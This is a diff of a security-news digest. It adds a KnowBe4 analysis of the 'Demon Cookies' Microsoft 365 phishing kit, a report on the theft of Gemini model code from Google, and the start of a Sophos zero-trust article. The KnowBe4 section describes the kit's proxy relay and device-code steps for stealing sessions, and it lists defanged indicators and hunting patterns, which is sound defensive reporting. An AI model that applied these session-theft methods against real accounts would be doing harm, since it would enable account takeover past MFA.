@@ -1,11 +1,545 @@
-# CI Overwatch digest: 2026-12-30 05:09 PHT
-428 articles, grouped by category. Each article: heading with link, date · source · vendor, evidence, summary, then the full article text.
+# CI Overwatch digest: 2026-12-30 10:38 PHT
+426 articles, grouped by category. Each article: heading with link, date · source · vendor, evidence, summary, then the full article text.
 Evidence flags show where each record came from and how complete it is, not whether the claims are true. first-party = the vendor's or an official body's own feed; press = independent outlet; aggregator = a Google News search result; N sources = distinct feeds covering the story; text = full text saved, excerpt only, or no text saved.
 
-## Attacks, Breaches & Threat Intel (428)
+## Attacks, Breaches & Threat Intel (426)
 ### [(VIRTUAL EVENT) Know Your Attack Surface: Getting Ahead of Cyber Threats](https://www.darkreading.com/events/virtual-event-know-your-attack-surface-getting-ahead-of-cyber-threats)
 2027-02-09 · Dark Reading
 Evidence: press · single source · no text
+
+### [Demon Cookies: A New Phishing Kit That Steals Microsoft 365 Sessions](https://blog.knowbe4.com/demon-cookies-phishing-kit-steals-m365-sessions)
+2026-12-29 · KnowBe4 Blog
+Evidence: first-party · single source · full text
+
+> 15, 2026, KnowBe4 Threat Lab tracked a small, focused campaign built on that kit: contract and “funding agreement” emails carrying an image-only PDF and a calendar invite
+
+Lead Analysts: Prabhakaran Ravichandhiran, Jeewan Singh Jalal
+
+The operators named the kit themselves. A version number, a designed login screen and optional two-step sign-in suggest a product, not a one-off phishing script.
+
+Its control panel greets them with “DEMON COOKIES // ACCESS” and a version label, “v3.5.9 - Cookies Panel,” served from a bare IP address on port 8443.
+
+Between Nov. 30 and Dec. 15, 2026, KnowBe4 Threat Lab tracked a small, focused campaign built on that kit: contract and “funding agreement” emails carrying an image-only PDF and a calendar invite. Both led, through a Google redirect, to a fake Adobe Acrobat Sign page and from there to a Microsoft sign-in that the attacker either relayed or fed with a code.
+
+This kit-based, phishing-as-a-service approach is part of a large trend. In 2024, toolkit-based phishing accounted for just 18.9% of the malicious emails processed by KnowBe4 Inbound Threat Detection & Response. By Q3 2026, that number jumped to 29.2%, representing a significant 54% increase.
+
+This newly identified “Demon Cookies” kit steals Microsoft 365 sessions in two ways. It relays the real Microsoft sign-in through an adversary-in-the-middle (AiTM) proxy and keeps the session cookie, or it tricks the victim into approving the attacker through Microsoft’s device code sign-in. Both work when the victim uses multi-factor authentication (MFA). We analyzed the emails, the attachments, the landing pages, a browser capture of the sign-in flow and a landing-page package recovered from the kit. This post covers the full chain, the campaign data and the indicators to hunt.
+
+Key Findings
+
+A named, versioned kit. The attacker's control panel calls itself "Demon v3.5.9 - Cookies Panel" and requires its own two-step sign-in. The version number and login security suggest a maintained product that is built to be reused. The panel's source carries the banner "DEMON QUANTICO — 3D Sovereign Access Deck for DEMON COOKIES."
+
+Two ways past MFA. One path relays the live Microsoft sign-in through retticom-ca[.]com and keeps the session cookie. The other runs a device code phish that has the victim approve the attacker on Microsoft’s real site.
+
+Two attachments, one link. Each email carried an image-only PDF and an ICS calendar invite. Both held the same call-to-action (CTA) link, wrapped in a Google redirect.
+
+Three bursts, each bigger than the last. Emails arrived Nov. 30 to Dec. 1, Dec. 10 to 11 and Dec. 14 to 15, 2026. The three waves held 11.1%, 42.9% and 46% of the emails, and the CTA domain changed with every wave.
+
+Manufacturing took the largest share. The campaign reached 13 sectors. Manufacturing accounted for 38.2% of targeted organizations. Finance and insurance followed at 11.8% each.
+
+Authentication failed almost everywhere. 98.1% of the emails failed DMARC, 94.3% failed SPF and 96.2% carried no DKIM signature from the sender.
+
+One flow, several brand skins. Notes in the recovered landing-page package say its flow is the same as the Adobe, cPanel, and DocuSign versions, and were last updated Oct. 16, 2026.
+
+When and Who Did the Campaign Hit?
+
+We first saw the campaign on Nov. 30, 2026. The campaign data in this post comes from KnowBe4’s Email and Collaboration Security tools. It arrived in three short waves, each with its own lure wording and its own CTA domains:
+
+Nov. 30 to Dec. 1: A contract and non-disclosure agreement (NDA) review lure, linking to ilord[.]com[.]br.
+
+Dec. 10 to 11: The first “Funding agreement” emails, linking to noacss[.]pk.
+
+Dec. 14 to 15: The same funding lure with new CTA domains: ferrofazestruturas[.]com[.]br, profresh[.]com and iselcru[.]com.
+
+Demon Cookies: Campaign Timeline
+
+Share of Demon Cookies phishing emails per day, Nov. 30 to Dec. 15, 2026 (UTC). The campaign arrived in three waves.
+
+Wave 1
+
+11.1%
+
+Nov. 30 to Dec. 1
+
+Contract and nondisclosure agreement lure
+
+9.5%
+
+1.6%
+
+Nov. 30
+
+Dec. 1
+
+Wave 2
+
+42.9%
+
+Dec. 10 to 11
+
+Funding agreement lure
+
+20.6%
+
+22.2%
+
+Dec. 10
+
+Dec. 11
+
+Wave 3
+
+46.0%
+
+Dec. 14 to 15
+
+Funding agreement lure
+
+11.1%
+
+34.9%
+
+Dec. 14
+
+Dec. 15
+
+Source: KnowBe4’s Email and Collaboration Security tools
+
+Figure 1: Timeline of the observed Demon Cookies phishing emails
+
+Each wave was larger than the one before it, and the single busiest day was Dec. 15, with 34.9% of all emails. A fresh link domain for every wave points to an operator who rotates CTAs and landing sites between sends, so a blocklist built from the first wave would have missed the next two.
+
+The volume was small and the targeting was not random. The emails reached organizations in 13 sectors, and manufacturing took the largest share at 38.2%. Finance and insurance followed at 11.8% each.
+
+Demon Cookies: Targeted Sectors
+
+Share of targeted organizations by sector.
+
+Manufacturing
+
+38.2%
+
+Finance
+
+11.8%
+
+Insurance
+
+11.8%
+
+Engineering
+
+5.9%
+
+Hospitality
+
+5.9%
+
+Investment
+
+5.9%
+
+Charity
+
+2.9%
+
+Construction
+
+2.9%
+
+Environmental
+
+2.9%
+
+Government
+
+2.9%
+
+Healthcare
+
+2.9%
+
+Mining & Materials
+
+2.9%
+
+Technology
+
+2.9%
+
+Source: KnowBe4’s Email and Collaboration Security tools
+
+Figure 2: Sectors targeted by the Demon Cookies campaign
+
+That mix is consistent with the lure: funding agreements, remittance statements, and payment schedules are documents that accounting and operations staff handle every week.
+
+What Did the Lure Look Like?
+
+The emails appeared to come from the recipient’s own address, a trick that makes a message read as internal. The subjects used finance language aimed at accounting and operations staff. Each email carried two attachments, and both hid the same link.
+
+Figure 3: Observed finance themed email lures
+
+Figure 4: PDF and ICS attachments found in the email lure
+
+The calendar invite. An ICS file titled “Payment Disclosure And Remittance Statement” listed the recipient as both organizer and attendee, set high priority and added a 15-minute reminder. The invite puts the link on the victim’s calendar a second time, so it can resurface even if the email itself is ignored.
+
+Figure 5: Calendar invite (ICS) attachment
+
+The image-only PDF. The PDF contained no script. Its only active element was the CTA link, which appears twice inside one compressed object. A file made of pictures and a link gives many attachment scanners nothing to flag.
+
+Figure 6: PDF attachment
+
+Both links went through a Google redirect before reaching the attacker’s page. The Google wrapper gives the first click a trusted look and can slip past filters that allow Google domains.
+
+Subjects rotate; the template does not. The emails followed two subject templates, one per lure (contract and NDA review, and funding agreement). Parts of each subject change from message to message, so almost no two subjects match exactly.
+
+Lure
+
+Subject Template
+
+Example
+
+Contract and NDA review
+
+<notice> — <document> — <department> — Reference <12 characters>
+
+Contract package for review — master service agreement — Agreement Management — Reference MeeiSGgOOXvp
+
+Funding agreement
+
+Funding agreement <type> — <date> | <department> | for <purpose> | <reference number>
+
+Funding agreement summary — 8 Dec 2026 | Workspace Update | for operations review | Reference-XXXXXXXXX
+
+Attachment names are personalized too:
+
+Payment_ScheduleReminder_<recipient>.ics
+
+Payment_Disclosure_And_Remittance_Statement_<ORG>-<recipient>.pdf
+
+The sender failed nearly every check. 98.1% of the messages failed Domain-based Message Authentication, Reporting and Conformance (DMARC), 94.3% failed Sender Policy Framework (SPF) and 96.2% had no DomainKeys Identified Mail (DKIM) signature from the sender.
+
+How Does the Attack Work?
+
+Both paths share the same front end: the email, the Google redirect, and the fake Adobe page. They split only at the step that defeats MFA, and both end with Microsoft issuing a valid session to the attacker.
+
+Demon Cookies: Attack Flow
+
+VictimAttackerMicrosoftDevice code path
+
+Adversary-in-the-middle (AiTM) path: a reverse proxy relays the Microsoft sign-in
+
+Victim
+
+Attacker infrastructure
+
+Real Microsoft service
+
+Device code path (alternate)
+
+Device code path: no proxy
+
+Phishing email
+
+Clicks the link
+
+Fake Adobe page
+
+Staged code
+
+Redirect hops
+
+Sign-in and MFA
+
+Reverse proxy
+
+Microsoft checks
+
+Session cookie
+
+Credentials captured
+
+Operator panel
+
+Account opens
+
+Device code page
+
+Approves MFA
+
+Tokens issued
+
+Attacker collects
+
+1
+
+2
+
+3
+
+4
+
+5
+
+6
+
+7
+
+8
+
+9
+
+10
+
+11
+
+A
+
+B
+
+C
+
+Solid outline: observed. Shaded: partly observed. Dashed outline and dashed arrows: inferred. Icon color on each step: who performs it.
+
+Figure 7: Demon Cookies kill chain, showing the shared front end and the two MFA-bypass paths.
+
+The AiTM path captures the password, the MFA answer, and the session cookie in one pass. The device code path never touches a password. The victim authorizes the attacker’s device on Microsoft’s real site.
+
+Path One: A Live Relay to the Real Microsoft Sign-In
+
+The link opened a page dressed as Adobe Acrobat Sign. It showed a “Funding Agreement” waiting for signature and asked for the user’s email address. A “verification code” then appeared, and a pop-up asked the user to type it back in.
+
+Figure 8: Adobe “Review Document” landing page
+
+That check is staged. The page’s own script generates the code and compares it with its own stored copy, so no Adobe or Microsoft service is involved. What it buys the attacker is a feeling of security: by the time the victim reaches the sign-in page, they have likely already “verified” once.
+
+Figure 9: Staged verification pop-up
+
+After the fake check, the page sent the user to retticom-ca[.]com with their email address appended after a #. Browsers do not send text after that symbol to the server, so web server logs on the landing host would not show who was targeted.
+
+Figure 10: Microsoft sign-in page relayed through the attacker’s domain
+
+The Microsoft sign-in page that followed is not a copy. The network capture shows Microsoft’s own server headers and API responses coming back through the attacker’s domain. That is the signature of an AiTM reverse proxy: the victim signs in to the real service through the attacker’s server, the proxy passes along the password and the MFA response, and it keeps the session cookie Microsoft issues. The attacker can then replay that cookie from another device without triggering a new MFA prompt.
+
+Path Two: Device Code Phishing
+
+A second page, titled “Adobe Acrobat Sign | Protected Document Review,” skips the proxy entirely. Hosted on Cloudflare Workers (sodjksfdf[.]safelink-ms3975994u5[.]workers[.]dev), it shows the victim a code, copies it to the clipboard on the first click, and opens a genuine Microsoft sign-in pop-up beside it.
+
+Figure 11: Device code phishing page
+
+The code is real. It belongs to a device authorization request the attacker started. When the victim enters it and approves MFA on Microsoft’s actual site, Microsoft issues access and refresh tokens to the attacker’s device, which has been polling for them. The page then redirects the victim to adobe[.]com, so nothing looks wrong.
+
+No password is typed into an attacker page on this path, and every Microsoft page the victim signs in on is Microsoft’s. The address bar on that step gives no warning.
+
+What Is Inside the Kit?
+
+The operator panel. The panel sits at 94[.]154[.]32[.]198 on port 8443. This is the attacker's private admin page, used to run the kit. Victims never see it. Its login page is titled "DEMON COOKIES // ACCESS" and labeled "v3.5.9 - Cookies Panel."
+
+Figure 12: Login page of the Demon Cookies operator panel
+
+The login page source posts the username and password as JSON, and when the server asks for two-step sign-in, the page adds a code field.
+
+Figure 13: Panel login code with two-step sign-in
+
+The source also carries a banner comment, “DEMON QUANTICO — 3D Sovereign Access Deck for DEMON COOKIES,” followed by color notes that read like an AI design prompt that was never cleaned out. That is a likely sign the interface was “vibe coded”: built by describing what you want in plain language to an AI assistant and letting it write the code.
+
+Figure 14: Banner comment in the Demon Cookies panel source
+
+The landing-page package. We also recovered the source files of a landing-page package from the kit:
+
+File
+
+What It Does
+
+secureshare.html
+
+The fake Adobe “Review Document” landing page
+
+secureshare.js
+
+Reads the target’s email and drives the fake verification step
+
+verify.html
+
+The “Confirm your access” code pop-up
+
+index.html
+
+Entry page of the package
+
+LINK-PARSING.txt
+
+Operator notes on building links and templates
+
+Figure 15: Multiple themes named in the kit’s notes file
+
+Three details stand out:
+
+One flow, several brands. The notes describe a blue DocuSign variant and say it follows “the same flow” as the adobe-, cpanel- and docusign-secureshare versions. The kit appears to ship one flow with swappable brand skins. The notes were last updated Oct. 16, 2026, about six weeks before the first email we saw, which suggests the kit was in use before this campaign.
+
+The code check talks only to itself. The page asks office_poll.php for a nine-character code (generate_code), opens the verify pop-up, then asks the same file to check it (verify_code). It can also generate the code in the browser with Math.random.
+
+The email is baked into the link. The page reads the target’s address from ?email= or ?e=, in plain text or base64. The notes tell the operator to put {EMAIL} in the letter template’s link, so every recipient gets a personal URL. The same templating explains the per-recipient attachment names.
+
+The package sat on a compromised or parked site with an open directory listing. A __MACOSX folder in that listing is a leftover from unzipping an archive made on a Mac, a sign the operator uploaded the kit as a ready-made bundle.
+
+Figure 16: File directory listing from the hosting site
+
+This kit is like a product, not a one-off script. It has version numbers, a secure login for its operators, ready-made brand themes and setup notes, which suggests it is maintained and be sold or rented to other attackers.
+
+What This Means for Defenders
+
+Hunt the lures. Search mail logs for the subject templates and attachment name patterns above (Payment_ScheduleReminder_<recipient>.ics and Payment_Disclosure_And_Remittance_Statement_<ORG>-<recipient>.pdf). Hunt by template, not exact subject, because the subjects rotate.
+
+Check your own DMARC. The emails appeared to come from the recipient's own address, which is what DMARC enforcement is built for. Publish a quarantine or reject policy and make sure inbound filtering acts on failures.
+
+Use phishing-resistant MFA. Passkeys and FIDO2 keys are bound to the real Microsoft domain, so an AiTM relay can't reuse them. Start with finance staff and administrators. This closes path one only.
+
+Block device code sign-in where you don't need it. A Microsoft Entra Conditional Access policy closes path two.
+
+Watch for Microsoft sign-in paths on other domains. Requests to /oauth20_authorize.srf and /ppsecure/post.srf on non-Microsoft domains are a strong relay signal. Alert on them or block them at the proxy.
+
+Train for these formats. Teach users to be wary of unexpected calendar invites, e-signature requests, and "enter this code" prompts, and to report them.
+
+How KnowBe4 Can Help
+
+This campaign borrows trusted brands and real Microsoft sign-in flows, so no single control is enough. The email looks internal, the Adobe page looks routine, and the Microsoft page is Microsoft's own, relayed through the attacker.
+
+Prepare your people. KnowBe4 Attack Simulation & Training gives admins the ability to run simulated phishing tests on users with lures like these. The Phish Alert Button gives them a one-click way to report.
+
+Act on what users report. KnowBe4 Email and Collaboration Security helps your team triage reports and find and remove matching messages from other mailboxes.
+
+Catch the signals before anyone clicks. Behavioral AI and natural language processing analyze mail-flow patterns for urgency, mismatched context, or a notification that does not fit how the sender normally behaves, not only known-bad domains. That matters when a billing alert links through a lookalike domain, abused cloud storage, or a real shared chat and looks clean at every technical layer.
+
+Indicators of Compromise
+
+All indicators are defanged. Check them through passive DNS or a sandbox. Do not resolve or browse them directly.
+
+Indicator
+
+Type
+
+Role
+
+retticom-ca[.]com
+
+Domain
+
+AiTM relay for Microsoft 365 credential and session theft
+
+sodjksfdf[.]safelink-ms3975994u5[.]workers[.]dev
+
+Domain
+
+Device code phishing page (Cloudflare Workers)
+
+94[.]154[.]32[.]198:8443
+
+IP:Port
+
+Demon Cookies operator panel
+
+ferrofazestruturas[.]com[.]br/esign
+
+URL
+
+CTA link (wave 3)
+
+iselcru[.]com
+
+Domain
+
+CTA link (wave 3)
+
+profresh[.]com
+
+Domain
+
+CTA link (wave 3)
+
+noacss[.]pk
+
+Domain
+
+CTA link (wave 2)
+
+ilord[.]com[.]br
+
+Domain
+
+CTA link (wave 1)
+
+av[.]f1maimigp[.]com/74gcEArAsg
+
+URL
+
+Default exit address in the kit source sample
+
+b62980f048ca42088047ed98186bcaaf
+
+Cloudflare Web Analytics Token
+
+Shared by the proxied pages. Unverified pivot for finding other operator domains
+
+Hunting Patterns
+
+Attachment names: Payment_ScheduleReminder_<recipient>.ics and Payment_Disclosure_And_Remittance_Statement_<ORG>-<recipient>.pdf
+
+ICS summary: “Payment Disclosure And Remittance Statement”
+
+Kit paths: /esign/doc/secureshare.html, /esign/doc/verify.html, and office_poll.php with generate_code and verify_code
+
+Microsoft sign-in paths on non-Microsoft hosts: /oauth20_authorize.srf and /ppsecure/post.srf
+
+Subject templates: “<notice> — <document> — <department> — Reference <12 characters>” and “Funding agreement <type> — <date> | <department> | for <purpose> | <reference number>”
+
+### [Hackers Breach Google Testing Environment and Steal Gemini Code](https://securityaffairs.com/206852/ai/hackers-breach-google-testing-environment-and-steal-gemini-code.html)
+2026-12-29 · Security Affairs
+Evidence: press · single source · full text
+
+> “The attacker exploited a vulnerability involving an employee credential to obtain copies of code from versions of two widely available AI models — Gemini 4 Hydrogen and Gemini...
+
+Hackers breached Google’s cloud testing environment and stole code from two Gemini models, raising concerns about AI industry security.
+
+Google has confirmed that hackers breached a cloud testing environment and stole code from five Gemini AI models. The intrusion happened over a single weekend, raising concerns about the growing risk of attacks targeting valuable AI technology.
+
+“On December 24 and 25, 2026, Google experienced a cyber intrusion into a standalone cloud testing environment hosting Gemini models.” reads the statement published by Google. “The attacker exploited a vulnerability involving an employee credential to obtain copies of code from versions of two widely available AI models — Gemini 4 Hydrogen and Gemini 4 Carbon.”
+
+That’s Google’s own account of how someone got in, and it confirms the weak point was a person’s login, not some exotic flaw in the infrastructure itself. Both models had been out for only a couple of months.
+
+Google said its security teams blocked the attacker’s access to the testing environment. The company found no evidence that the models had been altered, that employees were involved, or that customer, user or training data had been accessed. It also said there was no sign that the attacker had reached other models, including unreleased next-generation versions. Google added that its products and services continued to operate normally.
+
+Alphabet’s stock dropped nearly 2% on the news, underperforming the S&P 500 and Nasdaq, before clawing back some of that loss by early afternoon. The company also filed a disclosure with the US Securities and Exchange Commission, classifying this as a material cybersecurity incident, the kind of label that gets read closely on trading floors.
+
+Whether this actually matters depends entirely on what “code” means here, and cybersecurity experts aren’t shy about saying so. The impact depends on what the attackers actually stole. If they only took the software used to run the trained models and generate answers, the damage may be limited.
+
+But if the attackers stole the model weights, the consequences could be much more serious. Model weights are the numerical values that an AI model develops during training. They determine how the model processes information, recognizes patterns, makes connections and generates answers. In simple terms, they represent much of what the model has learned through its training.
+
+Developing these weights requires enormous computing power, large amounts of data, time and money. If a competitor obtained them, it could gain access to the results of Google’s expensive training process without having to repeat it. It might be able to study how the model works, reproduce some of its capabilities, adapt it for other purposes or use it as a starting point for developing a competing model.
+
+The theft of model weights could therefore mean much more than losing source code. It could expose one of the most valuable intellectual assets of an AI company.
+
+Carbon makes this more than an academic question. It carries advanced cybersecurity capabilities and, like similar cyber-focused models from other labs, has been kept away from the general public for safety reasons. Code tied to a model like that landing somewhere unintended is a different kind of problem than ordinary corporate espionage.
+
+Google says this breach is one instance of a wider pattern.
+
+“More broadly, we have seen a number of attempts to access, distill, or exfiltrate code of AI models from Google and other AI companies.” continues the statement. “To counter these attack campaigns, we combine automated detection, anti-distillation sampling, and rapid account enforcement with the layered controls of Google’s Secure AI Framework (SAIF).”
+
+It’s the kind of sentence that makes you wonder how many of those other attempts never made it to a blog post.
+
+This incident is the first publicly known case of code theft from a major AI company. Matt Suiche of Tolmo told Reuters that leading AI companies are now major targets because of the value of their technology. He also pointed to a recent security incident at French AI company Mistral, which affected its testing environments. It is not clear whether the two incidents are connected, but Suiche believes other AI companies may also have been hacked without making it public.
+
+“We assume that frontier labs have been targeted because they are highly valuable targets now, if not the most valuable target in the realm of computing,” Suiche told Reuters.
+
+AI companies are increasingly worried about espionage. Nvidia CEO Jensen Huang faces pressure over allegations involving a woman accused by some US officials of links to Chinese intelligence, which Beijing denies. In October, the FBI arrested a former OpenAI employee accused of planting a hidden recording device in an executive meeting room. Prosecutors said he appeared to have significant Saudi government support. In response, AI firms are increasing security spending and hiring former intelligence officers and insider threat specialists.
+
+“Countering fast-moving adversaries targeting leading AI companies requires collective defense.” Google concludes. “We’ll keep doing our part by sharing threat intelligence, coordinating with partners, restricting misuse, strengthening our defenses, and helping to raise the bar across the industry.”
+
+Follow me on Twitter: @securityaffairs and Facebook and Mastodon
+
+Pierluigi Paganini
+
+(SecurityAffairs – hacking, Google Gemini)
 
 ### [6 Things That Help Stop Today’s Fastest Attacks, Our New Year’s Gift to You](https://arcticwolf.com/resources/blog/6-things-that-help-stop-todays-fastest-attacks-our-new-years-gift-to-you/)
 2026-12-29 · Arctic Wolf Blog · Arctic Wolf
@@ -5169,42 +5703,6 @@ That's the whole point of a red team: find out where that trust actually breaks,
 
 Sophos Red Team runs thousands of offensive security engagements every year. It's our passion and we know how quickly security needs can shift: a routine web app pentest booked in January can turn into an urgent request for a stolen-identity assumed breach by March. From Offensive Security services, to DFIR & Readiness Services, our Security Services Retainer gives you a catalog of services to draw from and the flexibility to pivot whenever priorities do. If that's useful to you, please get in touch, we're happy to help.
 
-### [Vodafone UK Contacts 25,000 Customers After Cyberattack](https://securityaffairs.com/206666/data-breach/vodafone-uk-contacts-25000-customers-after-cyberattack.html)
-2026-12-27 · Security Affairs
-Evidence: press · single source · full text
-
-> The UK’s Information Commissioner’s Office said in mid-December that the country is now facing more than 100 cyberattacks a week that touch personal data, with 3,270 reported...
-
-Vodafone says hackers accessed limited data from fewer than 25,000 UK customers, adding to a wave of cyberattacks hitting British companies.
-
-Vodafone is the latest British company to report a cyberattack this December. The telecom operator said hackers accessed parts of its systems on December 22 and obtained information about some of its UK customers. The number affected is small compared with its 30 million customers, but the timing adds to a growing wave of attacks.
-
-The telco giant said its communication services were not affected.
-
-“The FTSE 100-listed company, which operates the largest mobile phone network in the UK and has about 30 million customers, said the breach on 22 December affected “limited parts” of its systems and compromised “limited information about some customers”.” reported The Guardian. “It said fewer than 25,000 customers were affected and it had immediately taken the systems concerned offline. After the move, the telecoms company contacted each of these customers to advise them what steps they could take to protect themselves, it said. The incident had not affected communication services, it added.”
-
-Vodafone’s response is also worth noting. Their investigation confirmed that an outside party accessed some customer information. The company did not disclose technical details about the intrusion, a circumstance that is common in the early stages of a data breach investigation.
-
-“We identified unauthorised access to limited parts of our digital environment and immediately took the affected systems offline to restrict that access.” reads the company’s statement. “Our investigation confirmed that an unauthorised third party accessed limited information about some customers. We notified affected customers directly about the incident, the information that may have been accessed, our response and steps they can take to protect themselves.”
-
-The exposed information varied from one customer to the next, so Vodafone contacted each person directly rather than send out a generic warning. That’s more work than a template email, but it’s also more useful if you’re the one affected.
-
-Vodafone isn’t fighting this battle alone this month. Sainsbury’s, Ryanair, Wizz Air, Jet2, Premier Inn, New Look, AJ Bell, Hargreaves Lansdown and Eurostar have all reported attacks in the same stretch of December, which starts to look less like a string of coincidences and more like a season. The UK’s Information Commissioner’s Office said in mid-December that the country is now facing more than 100 cyberattacks a week that touch personal data, with 3,270 reported breaches in the first nine months of 2026 alone, already closing in on last year’s total.
-
-There’s a bit of corporate backstory worth knowing here too. Vodafone took full control of Vodafone Three earlier this year, buying out Hong Kong’s CK Hutchison in a £4.3 billion deal that created the UK’s biggest mobile operator, serving around 28 million mobile customers and 1.9 million fixed broadband customers. A merger that size means more systems, more legacy infrastructure and more places for something to go wrong, though nothing suggests the integration itself played a role here.
-
-Vodafone’s closing message leans on reassurance more than detail.
-
-“We’ve detected no further suspicious activity since the incident.” the statement concludes. “We’ve notified UK authorities and regulators as standard practice and will continue taking steps to protect affected customers.”
-
-Whether that holds depends on what the investigation turns up next, and whether this ends up being the last Christmas-season breach disclosure of 2026, or just the latest one.
-
-Follow me on Twitter: @securityaffairs and Facebook and Mastodon
-
-Pierluigi Paganini
-
-(SecurityAffairs – hacking, data breach)
-
 ### [Vodafone hit by cyberattack before Christmas](https://news.google.com/rss/articles/CBMivgFBVV95cUxPZmJ5Nk4wQUVtTE5xUlpnaEdPM2VXS1VMSFJwTjlTaHg5cGpUX05pdTItN0xoNlNVSFE0bFhLemw3LUxQa2YtSTJzdWRrXy1aN1hTTDFGLWx2UnkwZGFmdTFWNktKeFh6UkNJSlpCTTFzN0JNaTFpdkVQdG96dVdNVW13V2k0ai14N1o2aU45VEU2M2dPMWplV1N6YTlrME12WVExVFNDWmhPMkYyNmktVHpXRk1oR1dzeHZfa2J3?oc=5)
 2026-12-27 · Google News: NCC Group · NCC Group
 Evidence: aggregator · aggregator only · no text
@@ -9600,7 +10098,7 @@ The Harder You Try, The Harder You Fail: The KeyTrap Denial-of-Service Algorithm
 Downgrading DNSSEC: How to Exploit Crypto Agility for Hijacking Signed Zones – USENIX Security 2023
 
 ### [Introducing Autonomous WAF: The attack is in the pattern](https://blog.cloudflare.com/autonomous-waf/)
-2026-12-22 · Cloudflare Blog · Cloudflare
+2026-12-22 · Cloudflare Security · Cloudflare
 Evidence: first-party · single source · full text
 
 > Today, we are announcing Autonomous WAF, a new capability of Cloudflare WAF that analyzes a zone's traffic over time to identify anomalies, stateful attacks, and agentic...
@@ -9942,7 +10440,7 @@ hxxps://kopiaiagent[.]com/kp/v1/provision
 hxxps://github[.]com/LINYIQ66/kopi-agent
 
 ### [Lessons from the front lines: Defending against AI-powered cyber attacks](https://blog.cloudflare.com/defending-against-ai-powered-cyber-attacks/)
-2026-12-22 · Cloudflare Blog · Cloudflare
+2026-12-22 · Cloudflare Security · Cloudflare
 Evidence: first-party · single source · full text
 
 > Another critical aspect to securing infrastructure from AI threats is ensuring all production and non-production domains are protected from web application, denial-of-service...
@@ -12181,6 +12679,364 @@ Evidence: press · single source · full text
 
 A US grand jury indictment unsealed on Monday names two alleged ShinyHunters members, 23-year-old Adel Zohair El Mainy and 27-year-old Rafael Lenoir. The two men, both French nationals, were arrested in France in 2025 and face prosecution. Also on Monday, another suspected ShinyHunter – one of the cybercrime gang’s alleged leaders, Pepijn van der Stap – appeared in a Dutch court where prosecutors reportedly named two intended victims of an alleged murder-for-hire plot that Van der Stap is accused of masterminding. Van der Stap allegedly hired a thug named “Alex” to kill Austin Larsen, a prominent security researcher who tracked ShinyHunters and associated threat group The Com for Google’s threat intelligence team. Wired first reported that Larsen was one of the two targeted individuals. The other alleged target was identified by Dutch news outlet RTL as “Adel E,” a French former member of ShinyHunters, who appears to be El Mainy. Larsen, who was first made aware of the murder plot against him in September, told The Register: “I am proud of my work tracking and disrupting cybercriminal groups and helping impacted organizations respond to their intrusions. Even after facing repeated threats and harassment from these groups over the years, the allegations in this case represent a serious escalation, and I am grateful to the FBI and Dutch authorities for their work.” Van der Stap, according to RTL, said the murder orders were “not meant to be taken seriously.” A ShinyHunters spokesperson previously told The Register, “we don't attack human beings.” According to the indictment, El Mainy and Lenoir were key members of ShinyHunters between 2020 and 2021, during which time they and other criminals victimized more than 60 companies in the US and abroad, stealing data and demanding ransom payments. In June 2023, the two men allegedly established BreachForums v2 as ShinyHunters’ primary data leak site and an online marketplace where other crooks could buy and sell stolen access credentials and hacking services. “El Mainy also profited by selling stolen data himself to forum members who reached out to him through the forum,” the court documents allege. “For example, in or about January 2024, El Mainy sold a database containing data that he had hacked from a telecommunications company that contained more than 70 million customer records, including the customers’ Social Security Numbers, dates of birth, and other PII to a member of BreachForums v2 for $10,000.” While the court documents don't name the victimized telecom firm, the date and 70 million customer record count match up with the massive AT&T breach, which has been attributed to ShinyHunters. By 2023, El Mainy had allegedly begun using the name ShinyHunters for his own cybercrime activities and extorting victim companies by demanding ransom payments in exchange for promising to destroy stolen data. In some cases, those promises were false, according to the court documents. “Not only did El Mainy lie to companies to obtain ransom payments, he also stole from other hackers by lying about the amount of ransom payments and keeping more than his agreed-upon share,” Acting US Attorney Neil Floyd for the Western District of Washington said in a statement, echoing allegations in the indictment. In one case, the crook allegedly demanded $300,000 to delete a foreign restaurant chain’s data. The victim paid him about $200,000, the court documents claim, adding that El Mainy did not delete the files. El Mainy apparently told his co-conspirators that he only received about $100,000 from the victim. After promising the other crims he would pay them 65 percent of the extortion money, he allegedly kept $135,000 of the payment instead of $70,000. El Mainy has been in French custody since his arrest in June 2025. Lenoir has been in French custody since his arrest in September 2025. If convicted in the US, the two men face lengthy sentences. The conspiracy charges carry a maximum penalty of 10 years in prison, and the conspiracy to commit wire fraud charge carries a maximum penalty of 27 years. Aggravated identity theft carries a mandatory penalty of two years in prison to run consecutively to any other sentence imposed, and wire fraud carries a maximum penalty of 20 years. In addition to El Mainy and Lenoir, at least three other alleged ShinyHunters members, including Van der Stap, have been arrested, and the FBI previously said law enforcement has arrested “multiple” suspects following the high-profile FBI hack in September. ®
 
+### [How Zero Trust, MFA, Conditional Access and ITDR Stop Identity Attacks](https://www.sophos.com/en-us/blog/how-zero-trust-mfa-conditional-access-and-itdr-stop-identity-attacks)
+2026-12-22 · Sophos Blogs · Sophos
+Evidence: first-party · single source · full text
+
+> Identity threat detection and response (ITDR) ITDR adds the detection layer that prevention controls lack: it watches identity systems for attacks and weaknesses, and responds...
+
+This article is part of an ongoing series from Sophos frontline security operations specialists, sharing the expertise they use to strengthen our industry-leading Managed Detection and Response (MDR) service and defend customers against evolving AI-era threats.
+
+Why the perimeter failed
+
+Traditional security assumed that anything inside the corporate network could be trusted. That assumption broke down as work moved to cloud services, personal devices, remote locations and third-party partners. Once an attacker steals a single credential, a perimeter model lets them move freely. Zero trust, as described in NIST SP 800-207, starts from the opposite premise: no user, device or network location is trusted by default. Every access request is authenticated, authorized and evaluated against current context before it is granted, and access is limited to the specific resource needed. Three principles anchor the model: verify explicitly, grant least privilege, and assume breach. The sections that follow cover the three controls that make those principles enforceable in daily operations: strong MFA, conditional access and ITDR. Identity is the focus because attackers now log in far more often than they break in.
+
+Advantages of a zero-trust model
+
+Zero trust reduces the damage a single compromised account or device can cause, while giving security teams better visibility and giving users more flexible access.
+
+Smaller blast radius. Least-privilege access and micro-segmentation stop an intruder who lands on one system from reaching the rest. Lateral movement, the step that turns a minor incident into a breach, becomes much harder.
+
+Protection for a distributed workforce. Access decisions depend on identity, device health and context rather than network location, so the same policy covers the office, home, and cloud-hosted applications.
+
+Stronger defense against credential theft. Stolen passwords are not enough on their own, because the device, risk level and location are also checked at each request.
+
+Better visibility and detection. Because every request is evaluated and logged, teams get a continuous record of who accessed what, from where, and under which conditions. That data speeds up investigation and anomaly detection.
+
+Easier compliance. Granular access controls and audit trails map well to frameworks such as NIST, ISO 27001, HIPAA and PCI DSS.
+
+Safer cloud and partner access. Contractors, vendors and SaaS applications can be given narrow, time-limited access without extending network trust.
+
